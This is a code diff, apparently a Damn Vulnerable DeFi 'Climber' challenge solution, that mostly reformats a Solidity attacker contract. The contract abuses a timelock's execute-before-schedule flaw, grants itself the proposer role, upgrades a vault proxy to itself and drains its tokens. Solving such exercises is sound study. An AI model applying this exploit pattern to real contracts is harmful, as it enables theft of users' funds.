@@ -96,16 +96,13 @@ contract ClimberChallenge is Test {
 
         //1. call Timelock to `grantRole` to attack contract for PROPOSER_ROLE
         //2. call Timelock to `updateDelay` to 0
-        //3. `schedule` the operations as PROPOSER_ROLE, target has to be a contract 
+        //3. `schedule` the operations as PROPOSER_ROLE, target has to be a contract
         //4. call Vault to `upgradeTo` the malicious implementation contract
         //5. call vault to call maliciouns sweepFunds to transfer all tokens to recovery address
 
         // delpoy a malicious contract ClimberAttacker
         ClimberAttacker attacker = new ClimberAttacker(recovery, vault, timelock, token);
         attacker.run();
-
-      
-
     }
 
     /**
@@ -117,106 +114,80 @@ contract ClimberChallenge is Test {
     }
 }
 
+contract ClimberAttacker {
+    ClimberVault vault;
+    ClimberTimelock timelock;
+    DamnValuableToken dvt;
+    address recovery;
 
-
-contract ClimberAttacker{
-        ClimberVault vault;
-        ClimberTimelock timelock;
-        DamnValuableToken dvt;
-        address recovery;
-
-    constructor(address _recovery, ClimberVault _vault, ClimberTimelock _timelock, DamnValuableToken _dvt){
-            recovery = _recovery;
-            vault = _vault;
-            timelock = _timelock;
-            dvt = _dvt;
-        }
+    constructor(address _recovery, ClimberVault _vault, ClimberTimelock _timelock, DamnValuableToken _dvt) {
+        recovery = _recovery;
+        vault = _vault;
+        timelock = _timelock;
+        dvt = _dvt;
+    }
 
     address[] public targets = new address[](5);
     uint256[] public values = new uint256[](5);
     bytes[] public dataElements = new bytes[](5);
-    
+
     function run() external {
-          //Attack Steps
+        //Attack Steps
         //1. call Timelock to `updateDelay` to 0
-        //2. call Timelock to `grantRole` to attack contract for PROPOSER_ROLE        
+        //2. call Timelock to `grantRole` to attack contract for PROPOSER_ROLE
         //3.  `schedule` the operations as PROPOSER_ROLE, target has to be a contract, have to call the malicious contract to scheldue, and the arguments have to be the state varibale so can get the full dataElements[]
         //4. call Vault to `upgradeTo` the malicious implementation contract
         //5. call vault to call maliciouns sweepFunds to transfer all tokens to recovery address
 
-          // set the targets[]
-        
+        // set the targets[]
+
         targets[0] = address(timelock);
         targets[1] = address(timelock);
         targets[2] = address(this);
         targets[3] = address(vault);
         targets[4] = address(vault);
-        
 
         // set the values[]
-        
+
         values[0] = 0;
         values[1] = 0;
         values[2] = 0;
         values[3] = 0;
         values[4] = 0;
-        
 
         // set the dataElements[]
-        
+
         //1. timelock call updateDelay to 0
-        dataElements[0] = abi.encodeWithSelector(
-            timelock.updateDelay.selector,
-            uint64(0)
-        );
+        dataElements[0] = abi.encodeWithSelector(timelock.updateDelay.selector, uint64(0));
         //2. timelock call grantRole to give attack contract PROPOSER_ROLE
-        dataElements[1] = abi.encodeWithSelector(
-            AccessControl.grantRole.selector,
-            PROPOSER_ROLE,
-            address(this)
-        );
-   
+        dataElements[1] = abi.encodeWithSelector(AccessControl.grantRole.selector, PROPOSER_ROLE, address(this));
+
         //3. attack contract call schedule operation
-        dataElements[2] = abi.encodeWithSelector(
-            this.scheduleSelf.selector,
-            targets,
-            values,
-            dataElements,
-            bytes32(0)
-        );
+        dataElements[2] = abi.encodeWithSelector(this.scheduleSelf.selector, targets, values, dataElements, bytes32(0));
 
         //4. upgradeTo the malicious implementation contract
-        dataElements[3] = abi.encodeWithSelector(
-            UUPSUpgradeable.upgradeToAndCall.selector,
-            address(this),
-            ""
-        );
+        dataElements[3] = abi.encodeWithSelector(UUPSUpgradeable.upgradeToAndCall.selector, address(this), "");
         //5. call sweepFunds to transfer all tokens to recovery address
-        dataElements[4] = abi.encodeWithSelector(
-            this.sweepFunds.selector,
-            address(dvt),
-            recovery
-        );
-        
-  
+        dataElements[4] = abi.encodeWithSelector(this.sweepFunds.selector, address(dvt), recovery);
+
         //execute all operations
         timelock.execute(targets, values, dataElements, bytes32(0));
     }
 
-    function scheduleSelf(
-    ) public {
+    function scheduleSelf() public {
         // have to use state Variable
         timelock.schedule(targets, values, dataElements, bytes32(0));
     }
 
     // proxy call this function donot have the state variable in the malicious contract
-    function sweepFunds(address token,address _recovery) public{
+    function sweepFunds(address token, address _recovery) public {
         // need to tranfer the receiver address as argument becuase the proxy donot have recovery address in his code
         // because the proxy will call, so the balance of the token is in the proxy address
-        IERC20(token).transfer(_recovery, IERC20(token).balanceOf(address(this)) );
+        IERC20(token).transfer(_recovery, IERC20(token).balanceOf(address(this)));
     }
+
     // need to implement IERC1822Proxiable to be upgrade to new contract
-    function proxiableUUID() public view returns(bytes32 slot){
+    function proxiableUUID() public view returns (bytes32 slot) {
         return ERC1967Utils.IMPLEMENTATION_SLOT;
     }
 }
